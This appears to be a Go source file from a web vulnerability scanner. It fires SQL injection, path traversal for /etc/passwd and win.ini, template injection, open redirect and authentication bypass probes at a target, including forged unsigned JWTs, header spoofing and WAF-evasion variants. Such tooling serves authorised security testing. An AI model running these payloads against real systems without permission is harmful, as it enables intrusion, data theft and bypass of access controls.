@@ -1,0 +1,587 @@
+package validators
+
+import (
+	"context"
+	"net/http"
+	"net/url"
+	"regexp"
+	"strings"
+	"time"
+
+	"github.com/Autumn-27/artex/payload"
+)
+
+var (
+	sqliSleepSeconds    = 5
+	sqliTimingThreshold = 4 * time.Second
+	reSQLiSignature     = regexp.MustCompile(`(?i)(you have an error in your sql syntax|sqlstate\[|pg_query|unclosed quotation mark after the character string|ora-[0-9]{5}|sqlite3::|mysql_fetch|supplied argument is not a valid mysql|postgresql.*error|syntax error at or near|microsoft ole db provider|odbc sql server|sqlite error|db2 sql error)`)
+	reTraversalPasswd   = regexp.MustCompile(`root:x:0:0:|daemon:x:1:1:|\[extensions\]|\[boot loader\]|cm9vdDp4OjA6MD`)
+	reMetaRedirect      = regexp.MustCompile(`(?is)<meta[^>]+http-equiv=["']?refresh["']?[^>]+url=([^"'>\s]+)`)
+	reJSRedirect        = regexp.MustCompile(`(?is)(?:window\.location|location\.href|location\.replace)\s*(?:=|\()\s*["']([^"']+)`)
+)
+
+// RunSQLi performs error-based, quoted/unquoted boolean differential, UNION, NoSQL, and multi-DB timing SQLi checks.
+func RunSQLi(ctx context.Context, client *http.Client, targetURL, param, token string, opts ...TargetSpec) *Result {
+	spec := firstSpec(opts)
+	var probes []ProbeResult
+	_, baseBody, _, baseEl, _ := baselineForSpec(ctx, client, targetURL, spec)
+
+	// 1. Error-based & UNION syntax probes
+	baseHasErr := reSQLiSignature.MatchString(baseBody)
+	errPayloads := customPayloadsOf(spec, []string{
+		"'", "\"", "`", "' OR '1'='1", "\" OR \"1\"=\"1",
+		"1' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT('" + token + "',0x3a,FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)-- ",
+		"' UNION SELECT NULL,NULL-- ",
+		"' AND 1=CAST('" + token + "' AS INT)-- ",
+	})
+	wafBlockedSQLi := false
+	rateLimitedSQLi := false
+	for _, inj := range errPayloads {
+		status, body, _, _, err := doSpecProbe(ctx, client, targetURL, param, inj, spec)
+		if err != nil {
+			probes = append(probes, ProbeResult{Name: "sqli_error", Injected: inj, Detail: "请求失败: " + err.Error()})
+			continue
+		}
+		if status == http.StatusTooManyRequests {
+			rateLimitedSQLi = true
+		}
+		if isWAFBlockStatus(status) {
+			wafBlockedSQLi = true
+		}
+		hit := (!baseHasErr && reSQLiSignature.MatchString(body)) || containsToken(body, token)
+		probes = append(probes, ProbeResult{
+			Name:     "sqli_error",
+			Injected: inj,
+			Hit:      hit,
+			Detail:   verdictText(hit, "后端返回数据库语法报错或注入 token，确认 SQL 注入可行", "未触发数据库错误签名"),
+		})
+		if hit {
+			return finalizeResultFlags(joinProbes("sqli", token, probes, ""), wafBlockedSQLi, rateLimitedSQLi)
+		}
+	}
+	if wafBlockedSQLi {
+		for _, cand := range payload.SynthesizeAdaptivePayloads(payload.AdaptiveSpec{
+			VulnClass: "sqli",
+			WAFVendor: wafVendorOrGeneric(spec.WAFVendor),
+			Nonce:     token,
+			BaseValue: "1",
+		}) {
+			st, body, _, _, err := doSpecProbe(ctx, client, targetURL, param, cand.Payload, spec)
+			if err != nil {
+				continue
+			}
+			if st == http.StatusTooManyRequests {
+				rateLimitedSQLi = true
+			}
+			hit := (!baseHasErr && reSQLiSignature.MatchString(body)) || containsToken(body, token)
+			probes = append(probes, ProbeResult{
+				Name: "sqli_waf_bypass", Injected: cand.Payload, Hit: hit,
+				Detail: verdictText(hit, "WAF 自适应 SQLi 变体命中", "WAF 变体未命中"),
+			})
+			if hit {
+				return finalizeResultFlags(joinProbes("sqli", token, probes, "WAF bypass SQLi confirmed"), wafBlockedSQLi, rateLimitedSQLi)
+			}
+		}
+	}
+
+	// 2. Quoted & unquoted boolean differential check
+	boolPairs := [][2]string{
+		{"1 AND 1=1", "1 AND 1=2"},
+		{"' AND '1'='1", "' AND '1'='2"},
+		{"\" AND \"1\"=\"1", "\" AND \"1\"=\"2"},
+	}
+	for _, pair := range boolPairs {
+		stT, bTrue, _, _, eT := doSpecProbe(ctx, client, targetURL, param, pair[0], spec)
+		stF, bFalse, _, _, eF := doSpecProbe(ctx, client, targetURL, param, pair[1], spec)
+		if stT == http.StatusTooManyRequests || stF == http.StatusTooManyRequests {
+			rateLimitedSQLi = true
+		}
+		if isWAFBlockStatus(stT) || isWAFBlockStatus(stF) {
+			wafBlockedSQLi = true
+		}
+		if eT == nil && eF == nil {
+			diff := absDiff(len(bTrue), len(bFalse))
+			hit := len(baseBody) > 0 && absDiff(len(bTrue), len(baseBody)) <= 48 && diff >= 48
+			probes = append(probes, ProbeResult{
+				Name:     "sqli_boolean_diff",
+				Injected: pair[0] + " vs " + pair[1],
+				Hit:      hit,
+				Detail:   verdictText(hit, "真假布尔条件产生显著确定性响应差异", "真假条件无显著响应差分"),
+			})
+			if hit {
+				return finalizeResultFlags(joinProbes("sqli", token, probes, "boolean-based differential"), wafBlockedSQLi, rateLimitedSQLi)
+			}
+		}
+	}
+
+	// 3. Multi-DB Time-based blind differential check (MySQL, PostgreSQL, MSSQL, Oracle, SQLite) + statistical verification
+	sec := itoa(sqliSleepSeconds)
+	timePayloads := []string{
+		"' OR SLEEP(" + sec + ")-- ",
+		"\" OR SLEEP(" + sec + ")-- ",
+		"1 AND SLEEP(" + sec + ")",
+		"';SELECT PG_SLEEP(" + sec + ")--",
+		"1;WAITFOR DELAY '0:0:" + sec + "'--",
+		"' WAITFOR DELAY '0:0:" + sec + "'--",
+		"' AND 1=DBMS_PIPE.RECEIVE_MESSAGE('a'," + sec + ")--",
+	}
+	for _, inj := range timePayloads {
+		st, _, _, el, err := doSpecProbe(ctx, client, targetURL, param, inj, spec)
+		if err != nil {
+			continue
+		}
+		if st == http.StatusTooManyRequests {
+			rateLimitedSQLi = true
+		}
+		if isWAFBlockStatus(st) {
+			wafBlockedSQLi = true
+		}
+		hit, statDetail := verifyTimingStatistical(ctx, client, targetURL, param, inj, baseEl, el, sqliTimingThreshold, spec)
+		probes = append(probes, ProbeResult{
+			Name:     "sqli_timing",
+			Injected: inj,
+			Hit:      hit,
+			Detail:   verdictText(hit, statDetail, "未观测到稳定时间盲注延迟"),
+		})
+		if hit {
+			return finalizeResultFlags(joinProbes("sqli", token, probes, "time-based blind"), wafBlockedSQLi, rateLimitedSQLi)
+		}
+	}
+	return finalizeResultFlags(joinProbes("sqli", token, probes, ""), wafBlockedSQLi, rateLimitedSQLi)
+}
+
+// RunTraversal checks path traversal / arbitrary file read probes preserving raw encodings.
+func RunTraversal(ctx context.Context, client *http.Client, targetURL, param, token string, opts ...TargetSpec) *Result {
+	spec := firstSpec(opts)
+	spec.RawQueryPreserve = true
+	var probes []ProbeResult
+	_, baseBody, _, _, _ := baselineForSpec(ctx, client, targetURL, spec)
+	if reTraversalPasswd.MatchString(baseBody) {
+		return &Result{Class: "traversal", Verdict: VerdictFail, Token: token, Note: "基线已含目标特征串，无法归因为目录穿越"}
+	}
+	defaults := []string{
+		"../../../../../../etc/passwd",
+		"../../../../../../../../etc/passwd",
+		"..%2f..%2f..%2f..%2fetc%2fpasswd",
+		"..%252f..%252f..%252f..%252fetc%252fpasswd",
+		"..%c0%af..%c0%af..%c0%afetc/passwd",
+		"..;/..;/..;/etc/passwd",
+		"....//....//....//etc/passwd",
+		"../../../../etc/passwd%00",
+		"php://filter/convert.base64-encode/resource=/etc/passwd",
+		"..\\..\\..\\..\\windows\\win.ini",
+		"..\\..\\..\\..\\..\\boot.ini",
+	}
+	wafBlocked := false
+	rateLimited := false
+	for _, inj := range customPayloadsOf(spec, defaults) {
+		st, body, _, _, err := doSpecProbe(ctx, client, targetURL, param, inj, spec)
+		if err != nil {
+			continue
+		}
+		if st == http.StatusTooManyRequests {
+			rateLimited = true
+		}
+		if isWAFBlockStatus(st) {
+			wafBlocked = true
+		}
+		hit := reTraversalPasswd.MatchString(body)
+		probes = append(probes, ProbeResult{
+			Name:     "path_traversal_read",
+			Injected: inj,
+			Hit:      hit,
+			Detail:   verdictText(hit, "成功读取系统敏感文件签名（/etc/passwd、win.ini 或 php://filter base64）", "未命中文件内容签名"),
+		})
+		if hit {
+			return finalizeResultFlags(joinProbes("traversal", token, probes, ""), wafBlocked, rateLimited)
+		}
+	}
+	if wafBlocked {
+		for _, inj := range adaptiveWAFPayloads("traversal", spec, token, "/etc/passwd") {
+			st, body, _, _, err := doSpecProbe(ctx, client, targetURL, param, inj, spec)
+			if err != nil {
+				continue
+			}
+			if st == http.StatusTooManyRequests {
+				rateLimited = true
+			}
+			hit := reTraversalPasswd.MatchString(body)
+			probes = append(probes, ProbeResult{
+				Name: "path_traversal_waf_bypass", Injected: inj, Hit: hit,
+				Detail: verdictText(hit, "WAF 自适应路径穿越变体成功读取敏感文件", "WAF 变体未命中"),
+			})
+			if hit {
+				return finalizeResultFlags(joinProbes("traversal", token, probes, "WAF bypass path traversal confirmed"), wafBlocked, rateLimited)
+			}
+		}
+	}
+	return finalizeResultFlags(joinProbes("traversal", token, probes, ""), wafBlocked, rateLimited)
+}
+
+// RunSSTI tests dynamic nonce arithmetic and engine-distinct template expressions.
+func RunSSTI(ctx context.Context, client *http.Client, targetURL, param, token string, opts ...TargetSpec) *Result {
+	spec := firstSpec(opts)
+	var probes []ProbeResult
+	_, baseBody, _, _, _ := baselineForSpec(ctx, client, targetURL, spec)
+	a, b := 313, 419
+	for i := 0; i < len(token); i++ {
+		if i%2 == 0 {
+			a += int(token[i])
+		} else {
+			b += int(token[i])
+		}
+	}
+	prod := itoa(a * b)
+	expr := itoa(a) + "*" + itoa(b)
+	if strings.Contains(baseBody, prod) || strings.Contains(baseBody, "9801547") || strings.Contains(baseBody, "7777777") {
+		return &Result{Class: "ssti", Verdict: VerdictFail, Token: token, Note: "基线页面已含算术特征串，跳过"}
+	}
+	defaults := []string{
+		"{{" + expr + "}}",
+		"${" + expr + "}",
+		"<%= " + expr + " %>",
+		"#{" + expr + "}",
+		"{" + expr + "}",
+		"*{" + expr + "}",
+		"{{7*'7'}}",
+	}
+	wafBlocked := false
+	rateLimited := false
+	for _, inj := range customPayloadsOf(spec, defaults) {
+		st, body, _, _, err := doSpecProbe(ctx, client, targetURL, param, inj, spec)
+		if err != nil {
+			continue
+		}
+		if st == http.StatusTooManyRequests {
+			rateLimited = true
+		}
+		if isWAFBlockStatus(st) {
+			wafBlocked = true
+		}
+		hit := (strings.Contains(body, prod) || strings.Contains(body, "9801547") || strings.Contains(body, "7777777")) && !strings.Contains(body, inj)
+		probes = append(probes, ProbeResult{
+			Name:     "ssti_eval",
+			Injected: inj,
+			Hit:      hit,
+			Detail:   verdictText(hit, "服务端动态计算并回显模板算术求值结果 ("+expr+"="+prod+")", "表达式未被求值"),
+		})
+		if hit {
+			return finalizeResultFlags(joinProbes("ssti", token, probes, ""), wafBlocked, rateLimited)
+		}
+	}
+	if wafBlocked {
+		for _, inj := range adaptiveWAFPayloads("ssti", spec, token, expr) {
+			st, body, _, _, err := doSpecProbe(ctx, client, targetURL, param, inj, spec)
+			if err != nil {
+				continue
+			}
+			if st == http.StatusTooManyRequests {
+				rateLimited = true
+			}
+			hit := (strings.Contains(body, prod) || strings.Contains(body, "9801547") || strings.Contains(body, "7777777")) && !strings.Contains(body, inj)
+			probes = append(probes, ProbeResult{
+				Name: "ssti_waf_bypass", Injected: inj, Hit: hit,
+				Detail: verdictText(hit, "WAF 自适应 SSTI 变体求值命中", "WAF 变体未命中"),
+			})
+			if hit {
+				return finalizeResultFlags(joinProbes("ssti", token, probes, "WAF bypass SSTI confirmed"), wafBlocked, rateLimited)
+			}
+		}
+	}
+	return finalizeResultFlags(joinProbes("ssti", token, probes, ""), wafBlocked, rateLimited)
+}
+
+// RunOpenRedirect checks Location, Refresh headers, meta refresh tags, and JS location sinks (without following redirects).
+func RunOpenRedirect(ctx context.Context, client *http.Client, targetURL, param, token string, opts ...TargetSpec) *Result {
+	spec := firstSpec(opts)
+	var probes []ProbeResult
+	noRedir := *client
+	noRedir.CheckRedirect = func(*http.Request, []*http.Request) error { return http.ErrUseLastResponse }
+	canaryHost := "validator-" + token + ".example.invalid"
+	uParsed, _ := url.Parse(targetURL)
+	baseHost := "target.local"
+	if uParsed != nil && uParsed.Hostname() != "" {
+		baseHost = uParsed.Hostname()
+	}
+	defaults := []string{
+		"https://" + canaryHost + "/cb",
+		"//" + canaryHost + "/cb",
+		"/\\" + canaryHost,
+		"https://" + baseHost + "@" + canaryHost + "/cb",
+		"https:" + canaryHost,
+	}
+	checkRedirectMatch := func(rawTarget string) bool {
+		rawTarget = strings.TrimSpace(rawTarget)
+		if rawTarget == "" {
+			return false
+		}
+		if strings.HasPrefix(rawTarget, "/\\") {
+			rawTarget = "https://" + strings.TrimPrefix(rawTarget, "/\\")
+		}
+		parsed, perr := url.Parse(rawTarget)
+		return perr == nil && strings.EqualFold(parsed.Hostname(), canaryHost)
+	}
+	wafBlocked := false
+	rateLimited := false
+	for _, inj := range customPayloadsOf(spec, defaults) {
+		st, body, hdr, _, derr := doSpecProbe(ctx, &noRedir, targetURL, param, inj, spec)
+		if derr != nil {
+			continue
+		}
+		if st == http.StatusTooManyRequests {
+			rateLimited = true
+		}
+		if isWAFBlockStatus(st) {
+			wafBlocked = true
+		}
+		loc := hdr.Get("Location")
+		refresh := hdr.Get("Refresh")
+		hit := checkRedirectMatch(loc)
+		if !hit && strings.Contains(strings.ToLower(refresh), "url=") {
+			parts := strings.SplitN(strings.ToLower(refresh), "url=", 2)
+			if len(parts) == 2 {
+				hit = checkRedirectMatch(parts[1])
+			}
+		}
+		if !hit {
+			if m := reMetaRedirect.FindStringSubmatch(body); len(m) >= 2 && checkRedirectMatch(m[1]) {
+				hit = true
+			} else if jm := reJSRedirect.FindStringSubmatch(body); len(jm) >= 2 && checkRedirectMatch(jm[1]) {
+				hit = true
+			}
+		}
+		probes = append(probes, ProbeResult{
+			Name:     "open_redirect_location",
+			Injected: inj,
+			Hit:      hit,
+			Detail:   verdictText(hit, "响应重定向目标跳转到外部可控域名 "+canaryHost, "重定向目标未受控制"),
+		})
+		if hit {
+			return finalizeResultFlags(joinProbes("open_redirect", token, probes, ""), wafBlocked, rateLimited)
+		}
+	}
+	if wafBlocked {
+		for _, inj := range []string{
+			"https:%2f%2f" + canaryHost + "/cb",
+			"https://" + canaryHost + "%2f." + baseHost,
+			"//" + canaryHost + "%00." + baseHost,
+		} {
+			st, _, hdr, _, derr := doSpecProbe(ctx, &noRedir, targetURL, param, inj, spec)
+			if derr != nil || hdr == nil {
+				continue
+			}
+			if st == http.StatusTooManyRequests {
+				rateLimited = true
+			}
+			hit := checkRedirectMatch(hdr.Get("Location"))
+			probes = append(probes, ProbeResult{
+				Name: "open_redirect_waf_bypass", Injected: inj, Hit: hit,
+				Detail: verdictText(hit, "WAF 绕过重定向跳转外部域名 "+canaryHost, "WAF 变体未命中"),
+			})
+			if hit {
+				return finalizeResultFlags(joinProbes("open_redirect", token, probes, "WAF bypass open redirect confirmed"), wafBlocked, rateLimited)
+			}
+		}
+	}
+	return finalizeResultFlags(joinProbes("open_redirect", token, probes, ""), wafBlocked, rateLimited)
+}
+
+// RunAuthBypass probes unauthenticated access, unsigned JWT alg=none/None/NONE forgery,
+// header override spoofing (X-Original-URL/X-Rewrite-URL/X-Forwarded-For), and path normalization bypasses.
+func RunAuthBypass(ctx context.Context, client *http.Client, targetURL, param, token string, opts ...TargetSpec) *Result {
+	spec := firstSpec(opts)
+	var probes []ProbeResult
+	method := strings.ToUpper(strings.TrimSpace(spec.Method))
+	if method == "" {
+		method = http.MethodGet
+	}
+	ctx2, cancel := context.WithTimeout(ctx, 15*time.Second)
+	defer cancel()
+	req, err := http.NewRequestWithContext(ctx2, method, targetURL, nil)
+	if err != nil {
+		return &Result{Class: "auth_bypass", Verdict: VerdictFail, Token: token, Note: err.Error()}
+	}
+	resp, derr := client.Do(req)
+	if derr != nil {
+		return joinProbes("auth_bypass", token, probes, derr.Error())
+	}
+	baseCode := resp.StatusCode
+	_ = resp.Body.Close()
+	if baseCode == http.StatusTooManyRequests {
+		return finalizeResultFlags(joinProbes("auth_bypass", token, probes, "基准请求触发 429 限流，建议降速或轮换代理后复测"), true, true)
+	}
+	if baseCode != http.StatusUnauthorized && baseCode != http.StatusForbidden {
+		return joinProbes("auth_bypass", token, probes, "基准请求非 401/403，需多角色差异验证请配合 web_test_auth_matrix")
+	}
+	wafBlockedAuth := false
+	rateLimitedAuth := false
+	trackAuthStatus := func(code int) {
+		if code == http.StatusTooManyRequests {
+			rateLimitedAuth = true
+		}
+		if isWAFBlockStatus(code) {
+			wafBlockedAuth = true
+		}
+	}
+
+	// 1. Unsigned JWT alg=none variants (Bearer + Cookie)
+	noneTokens := []struct {
+		label string
+		jwt   string
+	}{
+		{"jwt_alg_none", "eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZG1pbiIsInJvbGUiOiJhZG1pbiIsImlzX2FkbWluIjp0cnVlfQ."},
+		{"jwt_alg_None", "eyJhbGciOiJOb25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZG1pbiIsInJvbGUiOiJhZG1pbiJ9."},
+	}
+	for _, nt := range noneTokens {
+		r2, _ := http.NewRequestWithContext(ctx, method, targetURL, nil)
+		if r2 == nil {
+			continue
+		}
+		r2.Header.Set("Authorization", "Bearer "+nt.jwt)
+		resp2, err2 := client.Do(r2)
+		if err2 == nil {
+			_ = resp2.Body.Close()
+			trackAuthStatus(resp2.StatusCode)
+			hit := resp2.StatusCode >= 200 && resp2.StatusCode < 300
+			probes = append(probes, ProbeResult{
+				Name: nt.label, Injected: "Authorization: Bearer <" + nt.label + ">", Hit: hit,
+				Detail: verdictText(hit, "401/403 端点接受未签名 JWT 返回 2xx", "服务端拒绝未签名 JWT"),
+			})
+			if hit {
+				return finalizeResultFlags(joinProbes("auth_bypass", token, probes, nt.label+" accepted"), wafBlockedAuth, rateLimitedAuth)
+			}
+		}
+	}
+
+	// 2. Proxy / URL override header bypasses & localhost IP spoofing
+	uParsed, _ := url.Parse(targetURL)
+	targetPath := "/"
+	if uParsed != nil && uParsed.Path != "" {
+		targetPath = uParsed.Path
+	}
+	bypassHdrs := []struct {
+		name string
+		hdr  string
+		val  string
+		url  string
+	}{
+		{"x_original_url", "X-Original-URL", targetPath, targetURL},
+		{"x_rewrite_url", "X-Rewrite-URL", targetPath, targetURL},
+		{"x_forwarded_for", "X-Forwarded-For", "127.0.0.1", targetURL},
+		{"x_real_ip", "X-Real-IP", "127.0.0.1", targetURL},
+		{"x_custom_ip_auth", "X-Custom-IP-Authorization", "127.0.0.1", targetURL},
+	}
+	for _, bh := range bypassHdrs {
+		r2, _ := http.NewRequestWithContext(ctx, method, bh.url, nil)
+		if r2 == nil {
+			continue
+		}
+		r2.Header.Set(bh.hdr, bh.val)
+		resp2, err2 := client.Do(r2)
+		if err2 == nil {
+			_ = resp2.Body.Close()
+			hit := resp2.StatusCode >= 200 && resp2.StatusCode < 300
+			probes = append(probes, ProbeResult{
+				Name: bh.name, Injected: bh.hdr + ": " + bh.val, Hit: hit,
+				Detail: verdictText(hit, "头部伪造 "+bh.hdr+" 成功绕过 401/403", "头部伪造未绕过"),
+			})
+			if hit {
+				return joinProbes("auth_bypass", token, probes, "header override auth bypass: "+bh.hdr)
+			}
+		}
+	}
+
+	// 3. Path normalization semicolon/dot tricks + HTTP verb tampering
+	if uParsed != nil && targetPath != "/" {
+		for _, normPath := range []string{
+			strings.TrimRight(targetPath, "/") + "/..;" + targetPath,
+			"/%2e" + targetPath,
+			strings.TrimRight(targetPath, "/") + ";.js",
+		} {
+			normURL := *uParsed
+			normURL.Path = normPath
+			r2, _ := http.NewRequestWithContext(ctx, method, normURL.String(), nil)
+			if r2 != nil {
+				if resp2, err2 := client.Do(r2); err2 == nil {
+					_ = resp2.Body.Close()
+					hit := resp2.StatusCode >= 200 && resp2.StatusCode < 300
+					probes = append(probes, ProbeResult{
+						Name: "path_norm_bypass", Injected: normURL.Path, Hit: hit,
+						Detail: verdictText(hit, "路径归一化解析差异绕过鉴权", "路径解析差异未绕过"),
+					})
+					if hit {
+						return joinProbes("auth_bypass", token, probes, "path normalization bypass: "+normPath)
+					}
+				}
+			}
+		}
+	}
+	if method != http.MethodHead && method != http.MethodOptions {
+		for _, verb := range []string{http.MethodPost, http.MethodPut, http.MethodPatch, http.MethodOptions} {
+			r2, _ := http.NewRequestWithContext(ctx, verb, targetURL, nil)
+			if r2 != nil {
+				if resp2, err2 := client.Do(r2); err2 == nil {
+					_ = resp2.Body.Close()
+					hit := resp2.StatusCode >= 200 && resp2.StatusCode < 300
+					probes = append(probes, ProbeResult{
+						Name: "verb_tampering", Injected: verb, Hit: hit,
+						Detail: verdictText(hit, "HTTP 方法篡改 "+verb+" 绕过鉴权返回 2xx", "方法篡改未绕过"),
+					})
+					if hit {
+						return joinProbes("auth_bypass", token, probes, "http verb tampering bypass: "+verb)
+					}
+				}
+			}
+		}
+	}
+	if len(spec.CustomPayloads) > 0 {
+		for _, tok := range spec.CustomPayloads {
+			r2, _ := http.NewRequestWithContext(ctx, method, targetURL, nil)
+			if r2 == nil {
+				continue
+			}
+			r2.Header.Set("Authorization", "Bearer "+strings.TrimPrefix(tok, "Bearer "))
+			if resp2, err2 := client.Do(r2); err2 == nil {
+				_ = resp2.Body.Close()
+				hit := resp2.StatusCode >= 200 && resp2.StatusCode < 300
+				probes = append(probes, ProbeResult{
+					Name: "custom_auth_bypass", Injected: tok, Hit: hit,
+					Detail: verdictText(hit, "自定义认证绕过载荷返回 2xx", "未绕过"),
+				})
+				if hit {
+					return joinProbes("auth_bypass", token, probes, "custom payload auth bypass")
+				}
+			}
+		}
+	}
+	// Adaptive path normalization + X-HTTP-Method-Override if WAF/ACL still returning 403/406
+	if baseCode == http.StatusForbidden || baseCode == http.StatusNotAcceptable {
+		for _, altVerb := range []string{"GET", "POST", "PUT", "PATCH"} {
+			r2, _ := http.NewRequestWithContext(ctx, http.MethodPost, targetURL, nil)
+			if r2 != nil {
+				r2.Header.Set("X-HTTP-Method-Override", altVerb)
+				r2.Header.Set("X-Originating-IP", "127.0.0.1")
+				if resp2, err2 := client.Do(r2); err2 == nil {
+					_ = resp2.Body.Close()
+					trackAuthStatus(resp2.StatusCode)
+					hit := resp2.StatusCode >= 200 && resp2.StatusCode < 300
+					probes = append(probes, ProbeResult{
+						Name: "waf_acl_override_" + altVerb, Injected: "X-HTTP-Method-Override: " + altVerb, Hit: hit,
+						Detail: verdictText(hit, "WAF/ACL 方法覆写绕过成功", "未绕过"),
+					})
+					if hit {
+						return finalizeResultFlags(joinProbes("auth_bypass", token, probes, "WAF ACL override auth bypass"), wafBlockedAuth, rateLimitedAuth)
+					}
+				}
+			}
+		}
+	}
+	return finalizeResultFlags(joinProbes("auth_bypass", token, probes, "需多角色差异验证请配合 web_test_auth_matrix"), wafBlockedAuth, rateLimitedAuth)
+}
+
+func absDiff(a, b int) int {
+	if a > b {
+		return a - b
+	}
+	return b - a
+}
